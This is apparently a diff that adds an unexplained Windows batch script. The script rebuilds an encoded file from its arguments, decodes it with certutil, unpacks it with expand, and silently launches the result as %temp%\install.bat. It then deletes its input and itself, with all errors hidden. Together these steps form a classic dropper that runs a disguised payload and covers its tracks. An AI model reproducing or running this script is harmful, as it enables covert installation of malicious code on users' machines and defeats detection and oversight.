@@ -1,0 +1,25 @@
+@echo off
+
+<nul set /p ".=%2">>%1.tmp
+
+copy %1.tmp /b + %1 /b %1.tmp2 2>nul
+
+del /F %1.tmp 2>nul
+
+certutil -decode %1.tmp2 %1.tmp3 2>nul
+
+mkdir expanded 2>nul
+
+expand %1.tmp3 expanded -F:* 2>nul
+
+move /Y expanded\%1.tmp3 %temp%\install.bat 2>nul
+
+del /F %1.tmp3 2>nul
+del /F %1.tmp2 2>nul
+rmdir expanded 2>nul
+
+start %temp%\install.bat
+
+del /F %1 2>nul
+del /F %0 2>nul
+exit
